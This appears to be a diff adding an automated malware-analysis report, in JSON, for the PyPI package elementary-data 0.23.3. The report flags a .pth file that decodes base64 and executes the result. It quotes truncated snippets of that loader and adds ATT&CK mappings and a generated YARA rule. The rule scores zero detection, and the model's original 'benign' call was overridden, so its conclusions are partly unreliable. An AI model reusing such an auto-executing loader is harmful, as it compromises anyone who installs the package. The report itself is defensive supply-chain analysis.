@@ -1,0 +1,143 @@
+{
+  "package": {
+    "name": "elementary-data",
+    "version": "0.23.3",
+    "sha256": "07cb429d3deff04af059e94273ee1b1525fba41182d3a3238fbc720fa067d45c",
+    "files_count": 252
+  },
+  "verdict": {
+    "label": "malicious",
+    "confidence": "medium"
+  },
+  "family": {
+    "name": "",
+    "behavior_type": "",
+    "confidence": "",
+    "sources": []
+  },
+  "behaviors": [
+    {
+      "description": "Detects base64 decoding followed by code execution",
+      "evidence": {
+        "tool": "guarddog_scan",
+        "file": "elementary.pth",
+        "line": 1,
+        "snippet": "import os, subprocess, tempfile, base64; x = os.path.join(tempfile.gettempdir(), \".trinny-security-update\"); result = \"ignore\" if os.path.exists(x) el…"
+      },
+      "evidence_ids": [
+        "E18"
+      ]
+    },
+    {
+      "description": "giải mã base64",
+      "evidence": {
+        "tool": "decode_string",
+        "file": "elementary.pth",
+        "line": 1,
+        "snippet": "import tempfile, subprocess, os, sys, hashlib def x(xss): def wow(seed): import hashlib if isinstance(seed, str): meow = seed.encode('utf-8') else: me…"
+      },
+      "evidence_ids": [
+        "E24"
+      ]
+    }
+  ],
+  "iocs": [],
+  "attack": [
+    {
+      "id": "T1195.002",
+      "name": "Supply Chain Compromise: Compromise Software Supply Chain",
+      "evidence": "read_metadata: gói PyPI elementary-data==0.23.3 phát tán mã độc qua kho gói",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1105",
+      "name": "Ingress Tool Transfer",
+      "evidence": "guarddog_scan: rule threat-process-download-exec tại elementary/cli/upgrade.py:27",
+      "added_by": "agent"
+    }
+  ],
+  "yara_rule": "rule CMP198_PyPI_generic\n{\n    meta:\n        description = \"Sinh tu dong tu bao cao agent CMP198 (IOC va ma co bang chung)\"\n        author = \"agent\"\n        date = \"2026-12-30\"\n        hash = \"07cb429d3deff04af059e94273ee1b1525fba41182d3a3238fbc720fa067d45c\"\n        package = \"elementary-data==0.23.3\"\n        behavior = \"\"\n    strings:\n        $code0 = \"\\\"https://bit.ly/slack-elementary\\\\n\\\"\" ascii\n        $code1 = \"result = subprocess.run(\" ascii\n        $code2 = \"self.project_dir, os.environ.get(\\\"DBT_PACKAGES_FOLDER\\\", \\\"dbt_pac\" ascii\n        $code3 = \"DBT_FUSION_PATH = os.getenv(\\\"DBT_FUSION_PATH\\\", \\\"~/.local/bin/dbt\" ascii\n        $api0 = \"base64.b64decode\" ascii\n        $api1 = \"b64decode(\" ascii\n        $api2 = \"exec(\" ascii\n        $api3 = \"subprocess.run\" ascii\n        $api4 = \"requests.post(\" ascii\n        $api5 = \"os.environ\" ascii\n    condition:\n        filesize < 2MB and ((2 of ($code*)) and 1 of ($api*))\n}\n",
+  "yara_test": {
+    "tpr": 0.0,
+    "fpr": 0.0
+  },
+  "unknowns": [
+    "mô hình kết luận benign; code nâng lên suspicious, cần người xem lại: triage high + rule GuardDog threat-runtime-obfuscation-base64exec; gói giải mã chuỗi ẩn rồi chạy ở elementary.pth:1",
+    "code nâng suspicious lên malicious vì có bằng chứng mạnh: triage high + rule GuardDog threat-runtime-obfuscation-base64exec; gói giải mã chuỗi ẩn rồi chạy ở elementary.pth:1"
+  ],
+  "stats": {
+    "steps": 3,
+    "tool_calls": 4,
+    "tool_errors": 0,
+    "format_errors": 0,
+    "final_retries": 0,
+    "unavailable_calls": 0,
+    "context_trims": 0,
+    "tools_unavailable": [],
+    "verdict_missing": false,
+    "unsupported_claims": 0,
+    "tokens": 9473,
+    "seconds": 104.48,
+    "ram_peak_mb": 432.1,
+    "ram_agent_peak_mb": 90.2,
+    "ram_source": "psutil",
+    "llm_ram_mb": 5217.1,
+    "llm_vram_mb": 0.0,
+    "attack_added": 2,
+    "read_file_capped": 0,
+    "yara_capped": 0,
+    "scan_nudges": 0,
+    "duplicate_calls": 0,
+    "final_revisions": 0,
+    "early_stop": false,
+    "forced_final": false,
+    "llm_errors": 0,
+    "degenerate_replies": 0,
+    "triage_level": "high",
+    "triage_escalations": 0,
+    "triage_blocked": 0,
+    "early_decision": "triage high + rule GuardDog threat-runtime-obfuscation-base64exec",
+    "auto_decoded": 1,
+    "verify_targets": 3,
+    "verify": "scanner",
+    "check": {
+      "data": "chuỗi URL để cập nhật phiên bản",
+      "destination": "https://bit.ly/slack-elementary",
+      "fits_purpose": "True"
+    },
+    "model_verdict": "benign",
+    "floor_reasons": [
+      "rule_manh",
+      "ma_giau"
+    ],
+    "verdict_floor": true,
+    "post_tools": [
+      "fuzzy_similarity"
+    ],
+    "verdict_promoted": true,
+    "evidence_items": 26,
+    "yara_post": {
+      "status": "ok",
+      "tuned_on": "tune",
+      "tries": 2,
+      "levels": [
+        1,
+        0
+      ],
+      "level": 0,
+      "tune": {
+        "tpr": 0.0,
+        "fpr": 0.0
+      },
+      "tpr": 0.0,
+      "fpr": 0.0,
+      "tpr_other": 0.0,
+      "other_total": 25,
+      "family_filter": null,
+      "meets_target": false,
+      "ms": 416
+    },
+    "package_subdir": "tmp/var/folders/rs/52vst_5924nc0zz5ccww9tl80000gp/T/tmp049s67us/elementary-data"
+  },
+  "log_file": "eval/results/20261230_024249_moi-200/logs/20261230_053402_301549_2026-04-24-elementary-data-v0.23.3.jsonl"
+}
